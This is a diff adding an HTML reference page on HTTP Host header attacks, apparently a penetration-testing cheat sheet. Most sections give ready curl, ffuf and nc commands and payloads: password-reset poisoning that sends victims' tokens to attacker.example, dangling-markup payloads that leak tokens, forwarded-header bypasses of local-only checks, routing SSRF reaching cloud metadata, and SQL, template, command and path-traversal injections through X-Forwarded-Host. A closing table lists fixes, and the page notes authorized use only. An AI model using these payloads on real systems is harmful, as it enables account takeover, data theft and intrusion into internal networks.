@@ -1,0 +1,292 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Host header attacks — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">Host <span>header</span></div>
+  <span class="tag">HTTP Host header reference · the name a request asks for, and who believes it</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>Host header attacks — Reference</h1>
+    <div class="sub">One address, many sites. The request says which one it wants, and every layer reads that from a different place</div>
+  </div>
+  <div id="content">
+<p>A practical reference for testing what a server does with the <strong>Host header</strong> and with the headers proxies add to pass the original name on. Use only on systems you are authorized to test.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. One request, written down: status, size and title of the page with the real name.</span><span class="ln">2. More sites on the same address? Walk names in Host and compare with step 1.</span><span class="ln">3. Does it believe an invented name? Look for it in links, Location, canonical tags and mail.</span><span class="ln">4. Refused? The same name in X-Forwarded-Host, Forwarded and friends, then the malformed forms.</span><span class="ln">5. Anything that mails a link, calls itself or picks data by name: that is where the header lands.</span><span class="ln">6. A proxy in front: does it connect to whatever Host says?</span><span class="ln">7. Odd characters: Host first, then X-Forwarded-Host, which no proxy cleans.</span></code></pre>
+<h1 id="the-name-and-who-reads-it">The name, and who reads it</h1>
+<pre><code><span class="ln">GET /account HTTP/1.1</span><span class="ln">Host: shop.example          &lt;- which site, according to the client</span></code></pre>
+<table>
+<thead><tr><th>Layer</th><th>What it does with the name</th></tr></thead>
+<tbody>
+<tr><td>Reverse proxy, CDN, load balancer</td><td>Picks a backend or a cache entry. Often checks the name, sometimes rewrites it</td></tr>
+<tr><td>Web server</td><td>Picks a virtual host. An unknown name falls into the first or default one</td></tr>
+<tr><td>Application</td><td>Builds absolute links (mail, redirects, canonical tags), picks a tenant, decides what is "local"</td></tr>
+<tr><td>Anything behind</td><td>Reads <code>X-Forwarded-Host</code>, <code>X-Forwarded-For</code>, <code>X-Forwarded-Proto</code>, <code>X-Forwarded-Prefix</code> or <code>Forwarded</code>, if somebody told it to</td></tr>
+</tbody>
+</table>
+<p>Two rules of thumb. A layer that <strong>checks</strong> the name is rarely the layer that <strong>uses</strong> it. And a header a proxy is supposed to add can also be sent by the client, unless the proxy removes it.</p>
+<pre><code><span class="ln"><span class="c-cmt"># the same request under another name, without touching /etc/hosts</span></span><span class="ln">curl -s -H 'Host: other.example' http://203.0.113.10/</span><span class="ln">curl -s --resolve other.example:443:203.0.113.10 https://other.example/</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># status, size and title in one line, to compare many names</span></span><span class="ln">curl -s -o /tmp/page -w '%{http_code} %{size_download} ' -H 'Host: other.example' http://203.0.113.10/; grep -o '&lt;title&gt;[^&lt;]*' /tmp/page</span></code></pre>
+<h1 id="names">More sites on the same address</h1>
+<p>A hidden virtual host is a whole site that nobody linked to: staging, an intranet, an admin panel, last year's copy.</p>
+<pre><code><span class="ln"><span class="c-cmt"># an invented name first: that is what "not a site" looks like</span></span><span class="ln">curl -s -o /dev/null -w '%{http_code} %{size_download}\n' -H 'Host: zqx-nothing.example.com' http://203.0.113.10/</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># a short list by hand</span></span><span class="ln">for n in www mail dev test staging beta admin intranet internal old api portal vpn; do</span><span class="ln">  echo "$n $(curl -s -o /dev/null -w '%{http_code} %{size_download}' -H "Host: $n.example.com" http://203.0.113.10/)"</span><span class="ln">done</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># a long one, filtering the size of the default page</span></span><span class="ln">ffuf -u http://203.0.113.10/ -H 'Host: FUZZ.example.com' -w subdomains.txt -fs 1532</span><span class="ln">gobuster vhost -u http://example.com --append-domain -w subdomains.txt</span></code></pre>
+<p>Names also come from the TLS certificate (<code>openssl s_client -connect host:443 | openssl x509 -noout -ext subjectAltName</code>), from links and scripts on the pages already known, from DNS and from error pages.</p>
+<h1 id="local">Only from the machine itself</h1>
+<p>"Local" is sometimes decided by the name asked for, not by where the request comes from.</p>
+<pre><code><span class="ln">for n in localhost localhost:80 127.0.0.1 '[::1]' 127.1 0.0.0.0 admin internal intranet; do</span><span class="ln">  echo "$n $(curl -s -o /dev/null -w '%{http_code} %{size_download}' -H "Host: $n" http://203.0.113.10/admin)"</span><span class="ln">done</span></code></pre>
+<table>
+<thead><tr><th>It still says 403</th><th>Try</th></tr></thead>
+<tbody>
+<tr><td>It wants an exact value</td><td>With and without the port: <code>localhost</code>, <code>localhost:80</code>, <code>localhost:8080</code></td></tr>
+<tr><td>It looks at the address, not the name</td><td><code>X-Forwarded-For: 127.0.0.1</code>, <code>X-Real-IP</code>, <code>X-Client-IP</code>, <code>True-Client-IP</code>, <code>Forwarded: for=127.0.0.1</code></td></tr>
+<tr><td>A range is wanted</td><td>An address inside it: <code>X-Forwarded-For: 10.0.0.7</code>. With a list, try both ends: <code>1.2.3.4, 10.0.0.7</code></td></tr>
+<tr><td>A proxy insists on its own name</td><td>The good name in the request line and the other in Host (see the table of forms below)</td></tr>
+</tbody>
+</table>
+<p>To browse a page like that, make the change in every request: a *Match and replace* rule in Burp or Caido, or <code>mitmdump -p 8081 --modify-headers '/~q/Host/localhost'</code>.</p>
+<h1 id="reset">The link in the mail</h1>
+<p>Applications build absolute links from the request: "forgot your password", invitations, e-mail confirmation, magic links. If the name in that link is yours, the secret in it is delivered to you as soon as somebody, or something, opens it.</p>
+<pre><code><span class="ln"><span class="c-cmt"># 1. with an account of your own: does the link follow the header?</span></span><span class="ln">curl -s -H 'Host: attacker.example' -d 'username=me' http://target.example/forgot-password</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># 2. with the victim's name, pointing at a server whose log you can read</span></span><span class="ln">curl -s -H 'Host: attacker.example' -d 'username=victim' http://target.example/forgot-password</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># 3. the token arrives in the path. It is good on the real site</span></span><span class="ln">curl -s -d 'token=...&amp;password=...' http://target.example/reset-password</span></code></pre>
+<p>Who opens the link: the person, if the message looks right, and before them the mail scanner, a link previewer or an antivirus gateway. One request is enough.</p>
+<p>Not only links: <code>&lt;base href&gt;</code>, <code>&lt;link rel=canonical&gt;</code>, script and style addresses, OAuth <code>redirect_uri</code>, the <code>Location</code> of a redirect and the "from" address of the mail.</p>
+<h1 id="headers">When Host is checked</h1>
+<p>The proxy or the application refuses an unknown Host. The name can still arrive another way.</p>
+<table>
+<thead><tr><th>Send</th><th>Why it works</th></tr></thead>
+<tbody>
+<tr><td><code>X-Forwarded-Host: attacker.example</code></td><td>The framework prefers it over Host when it thinks it is behind a proxy</td></tr>
+<tr><td><code>X-Host</code>, <code>X-Forwarded-Server</code>, <code>X-HTTP-Host-Override</code>, <code>X-Original-Host</code></td><td>Somebody's own code reads them</td></tr>
+<tr><td><code>Forwarded: host=attacker.example</code></td><td>The standard header (RFC 7239). Often forgotten when the X- one is removed</td></tr>
+<tr><td><code>X-Forwarded-Host: attacker.example, good.example</code></td><td>Some stacks take the first value and some the last</td></tr>
+<tr><td><code>GET http://good.example/path</code> + <code>Host: attacker.example</code></td><td>The proxy routes by the request line, the application reads Host</td></tr>
+<tr><td>Two <code>Host</code> lines, in both orders</td><td>Each layer picks a different one</td></tr>
+<tr><td>A space or a tab before the second <code>Host:</code></td><td>One layer sees a folded line, the other a header</td></tr>
+<tr><td><code>Host: good.example:80@attacker.example</code></td><td>The link becomes <code>http://good.example:80@attacker.example/...</code></td></tr>
+<tr><td><code>Host: attacker.example?good.example</code> · <code>good.example.attacker.example</code></td><td>A check that only looks at the end, or at the start</td></tr>
+<tr><td><code>Host: good.example:anything</code></td><td>Only the name is compared. See the port, below</td></tr>
+<tr><td>A second request on the same connection</td><td>Only the first request of a connection is checked</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">for k in X-Forwarded-Host X-Host X-Forwarded-Server X-HTTP-Host-Override X-Original-Host; do</span><span class="ln">  curl -s -o /dev/null -H "$k: attacker.example" -d 'username=me' http://target.example/forgot-password</span><span class="ln">done</span><span class="ln">curl -s -H 'Forwarded: for=198.51.100.7;host=attacker.example;proto=https' -d 'username=me' http://target.example/forgot-password</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># the full address in the request line, another name in Host</span></span><span class="ln">curl -s --request-target 'http://target.example/forgot-password' -H 'Host: attacker.example' -d 'username=me' http://target.example/</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># two Host lines: curl sends one, so by hand</span></span><span class="ln">printf 'POST /forgot-password HTTP/1.1\r\nHost: target.example\r\nHost: attacker.example\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 11\r\nConnection: close\r\n\r\nusername=me' | nc target.example 80</span></code></pre>
+<p>Other headers of the same family end up in links too: <code>X-Forwarded-Proto</code> (the scheme), <code>X-Forwarded-Port</code> and <code>X-Forwarded-Prefix</code> (a path placed right after the name).</p>
+<h1 id="port">Only the port gets through</h1>
+<p>The name is compared and whatever follows the colon is kept. If the message is HTML, that is room for markup: open a tag with an address in quotes and never close it. Everything up to the next quote of the same kind, new password or token included, travels in the address (*dangling markup*).</p>
+<pre><code><span class="ln"><span class="c-cmt"># the mail writes href="..." : close it, then open yours with the other kind of quote</span></span><span class="ln">X-Forwarded-Host: good.example:"&gt;&lt;a href='//attacker.example/c?</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># the mail writes href='...' : the other way round</span></span><span class="ln">X-Forwarded-Host: good.example:'&gt;&lt;a href="//attacker.example/c?</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># a picture loads when the message is opened, with nobody clicking</span></span><span class="ln">X-Forwarded-Host: good.example:"&gt;&lt;img src='//attacker.example/c?</span></code></pre>
+<p>Read one of your own messages in raw form first, to see which quotes it uses and what follows the link. Most web servers and proxies answer 400 to these characters in <code>Host</code>, and none of them looks inside <code>X-Forwarded-Host</code>. With no room for a tag, a real port still sends the reader to another service on the same machine: <code>Host: good.example:8080</code>.</p>
+<h1 id="tenants">One session, many tenants</h1>
+<p>A product that gives each customer a subdomain often chooses the data by name and checks the session separately.</p>
+<pre><code><span class="ln"><span class="c-cmt"># my session, somebody else's name</span></span><span class="ln">curl -s -b jar -H 'Host: other-customer.example.com' http://203.0.113.10/api/users</span><span class="ln">for k in X-Forwarded-Host X-Host X-Original-Host X-Tenant X-Tenant-Id X-Organization; do</span><span class="ln">  curl -s -o /dev/null -w "$k %{size_download}\n" -b jar -H "$k: other-customer.example.com" https://me.example.com/api/users</span><span class="ln">done</span></code></pre>
+<p>A size that changes is somebody else's data. It is an access control fault: the session must say which tenant it belongs to, and the two must be compared.</p>
+<h1 id="callback">The server calls itself</h1>
+<p>To render a PDF, a preview or a health check, the server requests one of its own addresses and builds it from the request's name.</p>
+<pre><code><span class="ln"><span class="c-cmt"># 1. where does the call go? a listener of mine as the name</span></span><span class="ln">curl -s -H 'Host: attacker.example' http://target.example/status</span><span class="ln"><span class="c-cmt"># the request that arrives is the server's own: path, cookies, internal keys, tokens</span></span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># 2. answer it with a redirect to something internal: if the page shows the answer, it is a full SSRF</span></span><span class="ln"><span class="c-cmt">#    HTTP/1.1 302 Found</span></span><span class="ln"><span class="c-cmt">#    Location: http://127.0.0.1:8080/admin</span></span></code></pre>
+<p>What a self-call usually carries: an internal API key, a service token, a session of a privileged user or the path of an endpoint nobody documented.</p>
+<h1 id="routing">The proxy connects to whatever Host says</h1>
+<p>A proxy that routes on the Host header without a list of backends is an open door into the network behind it (*routing-based SSRF*).</p>
+<pre><code><span class="ln"><span class="c-cmt"># does it? a listener of mine, and a port where nothing listens</span></span><span class="ln">curl -s -H 'Host: attacker.example' http://edge.example/</span><span class="ln">curl -s -o /dev/null -w '%{http_code} %{time_total}\n' -H 'Host: 127.0.0.1:1' http://edge.example/</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># ports of the machine itself, then the neighbours</span></span><span class="ln">for p in 80 81 3000 5000 8000 8080 8443 8888 9000 9200; do</span><span class="ln">  echo "$p $(curl -s -o /dev/null -w '%{http_code} %{size_download}' -H "Host: 127.0.0.1:$p" http://edge.example/)"</span><span class="ln">done</span><span class="ln">ffuf -u http://edge.example/ -H 'Host: 192.168.0.FUZZ' -w &lt;(seq 1 254) -mc all -fc 502,504</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># then talk to it</span></span><span class="ln">curl -s -H 'Host: 127.0.0.1:8080' http://edge.example/admin</span><span class="ln">curl -s -H 'Host: 169.254.169.254' http://edge.example/latest/meta-data/</span></code></pre>
+<table>
+<thead><tr><th>Answer</th><th>Meaning</th></tr></thead>
+<tbody>
+<tr><td>502 at once</td><td>It tried and nothing listens there</td></tr>
+<tr><td>504 after a while</td><td>It tried, and the address does not answer or is filtered</td></tr>
+<tr><td>The same page as always</td><td>It ignores Host for routing. Try the request line: <code>GET http://192.168.0.7/ HTTP/1.1</code></td></tr>
+</tbody>
+</table>
+<h1 id="code">The name reaches code</h1>
+<p>The name picks a customer, a theme or a folder, so it ends up in a query, a path, a template or a command. The tests are the usual ones, in an unusual place.</p>
+<pre><code><span class="ln"><span class="c-cmt"># one quote and two; a sum in a template; a command</span></span><span class="ln">X-Forwarded-Host: x'</span><span class="ln">X-Forwarded-Host: x''</span><span class="ln">X-Forwarded-Host: {{7*7}}</span><span class="ln">X-Forwarded-Host: x;id</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># SQL: true and false, then a UNION with as many columns as the page prints</span></span><span class="ln">X-Forwarded-Host: x' OR '1'='1</span><span class="ln">X-Forwarded-Host: x' UNION SELECT group_concat(sql, ' '), 'x' FROM sqlite_master-- </span><span class="ln">X-Forwarded-Host: x' UNION SELECT table_name, column_name FROM information_schema.columns-- </span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># a folder per site</span></span><span class="ln">X-Forwarded-Host: ../../../../etc/passwd</span></code></pre>
+<table>
+<thead><tr><th>Who reads Host first</th><th>Lets through</th></tr></thead>
+<tbody>
+<tr><td>Apache, Tomcat</td><td>Letters, digits, dots and hyphens. Anything else is a 400</td></tr>
+<tr><td>nginx</td><td>Everything but spaces, <code>/</code> and <code>..</code></td></tr>
+<tr><td>PHP's or Node's own server, gunicorn, uvicorn</td><td>Everything</td></tr>
+<tr><td>Any of them, in <code>X-Forwarded-Host</code></td><td>Everything: no proxy validates it</td></tr>
+</tbody>
+</table>
+<p>Without spaces: <code>x'or(1=1)or'1'='2</code> and <code>x'union(select(1),(2))--</code>. Tools that only send payloads with spaces report "not injectable" when the proxy answered 400 to all of them.</p>
+<h1 id="chain">Putting it together</h1>
+<p>A fixed name is not the end of it: the link still has other parts.</p>
+<pre><code><span class="ln">http://  intranet.example  /prefix  /reset?token=...</span><span class="ln"> scheme        name          path</span><span class="ln">   |             |             |</span><span class="ln">X-Forwarded-Proto            X-Forwarded-Prefix, X-Original-URL, X-Rewrite-URL</span></code></pre>
+<table>
+<thead><tr><th>Pasted after a fixed name</th><th>The link becomes</th><th>Goes to</th></tr></thead>
+<tbody>
+<tr><td><code>@attacker.example</code></td><td><code>http://intranet.example@attacker.example/reset?...</code></td><td>attacker.example, with the name as user name</td></tr>
+<tr><td><code>.attacker.example</code></td><td><code>http://intranet.example.attacker.example/reset?...</code></td><td>a subdomain of attacker.example</td></tr>
+<tr><td><code>:8080</code></td><td><code>http://intranet.example:8080/reset?...</code></td><td>another service of the same machine</td></tr>
+</tbody>
+</table>
+<p>A typical chain: a hidden virtual host found by its name, an address restriction answered with <code>X-Forwarded-For</code>, and a link that leaves by whatever header still reaches it.</p>
+<h1 id="reporting-and-fixing">Reporting and fixing</h1>
+<table>
+<thead><tr><th>Finding</th><th>Fix</th></tr></thead>
+<tbody>
+<tr><td>Links built from the request</td><td>Take the site's address from configuration, never from Host or a forwarded header</td></tr>
+<tr><td>Unknown names served</td><td>A default virtual host that answers nothing, and an allow-list of names in the application (<code>ALLOWED_HOSTS</code>, trusted hosts)</td></tr>
+<tr><td>Forwarded headers believed</td><td>Accept them only from the proxy's address, and make the proxy overwrite them, not append</td></tr>
+<tr><td>"Local" decided by name or header</td><td>Bind the service to loopback or check the socket's address. No header says where a request comes from</td></tr>
+<tr><td>Tenant by name</td><td>Store the tenant in the session and compare it on every request</td></tr>
+<tr><td>Proxy routes on Host</td><td>A fixed list of backends. Never connect to a name taken from the request</td></tr>
+<tr><td>The name in a query or a path</td><td>It is input: bind parameters, allow-list of names</td></tr>
+<tr><td>Mail scanners open links</td><td>Tokens that expire quickly and work once, and a confirmation step on the reset page</td></tr>
+</tbody>
+</table>
+<p>In a report, show the request with the changed header, the message or page that carried the attacker's name, and the request that reached your server with the secret in it.</p>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
